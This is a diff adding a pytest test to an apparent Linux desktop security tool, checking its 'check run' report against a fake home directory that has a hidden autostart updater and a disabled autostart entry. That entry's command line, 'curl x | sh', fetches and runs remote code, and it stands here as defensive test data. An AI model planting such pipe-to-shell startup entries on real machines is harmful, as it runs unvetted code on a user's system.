@@ -245,3 +245,41 @@ def test_hardening_fixture_matches_a_default_desktop(
         path.write_text(json.dumps(got, indent=2) + "\n", encoding="utf-8")
     want = json.loads(path.read_text(encoding="utf-8"))
     assert want == got, f"hardening.json is out of date; run UPDATE_FIXTURES=1 pytest {__file__}"
+
+
+def test_check_fixture_matches_a_fake_home(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    """check.json: `check run` on a home with a hidden autostart program and one item oysterAV
+    switched off, an empty system, no processes and no rootkit run yet."""
+    from oyst_core import checkup, startup_fix, startup_items
+    from oyst_core.privileged import rootkit_sweep
+
+    home = tmp_path / "home"
+    monkeypatch.setenv("HOME", str(home))
+    for name in ("XDG_CONFIG_HOME", "XDG_DATA_HOME", "XDG_STATE_HOME"):
+        monkeypatch.delenv(name, raising=False)
+    auto = home / ".config/autostart"
+    auto.mkdir(parents=True)
+    hidden = home / ".local/share/.x/updater"
+    hidden.parent.mkdir(parents=True)
+    hidden.write_text("#!/bin/sh\n")
+    (auto / "updater.desktop").write_text(f"[Desktop Entry]\nName=Updater\nExec={hidden}\n")
+    (auto / "old.desktop").write_text("[Desktop Entry]\nName=Old helper\nExec=curl x | sh\n")
+    real = startup_items.snapshot
+    monkeypatch.setattr(startup_items, "unowned", lambda paths: None)
+    monkeypatch.setattr(
+        checkup.startup_items, "snapshot", lambda h: real(h, root=tmp_path / "root")
+    )
+    monkeypatch.setattr(checkup.process_check, "snapshot", lambda home=None: [])
+    monkeypatch.setattr(rootkit_sweep, "read_result", lambda: None)
+    old = next(i for i in real(home, root=tmp_path / "root") if i.name.startswith("Old helper"))
+    assert startup_fix.disable(old.id)["ok"]
+    result = CliRunner().invoke(cli, ["check", "run", "--json"])
+    got = normalise(json.loads(result.output), str(home))
+    path = FIXTURES / "check.json"
+    if UPDATE:
+        path.write_text(json.dumps(got, indent=2) + "\n", encoding="utf-8")
+    want = json.loads(path.read_text(encoding="utf-8"))
+    assert compatible(shape(want), shape(got)), (
+        f"check.json is out of date; UPDATE_FIXTURES=1 {path}"
+    )
+    assert [r["group"] for r in got["rows"]] == [r["group"] for r in want["rows"]]
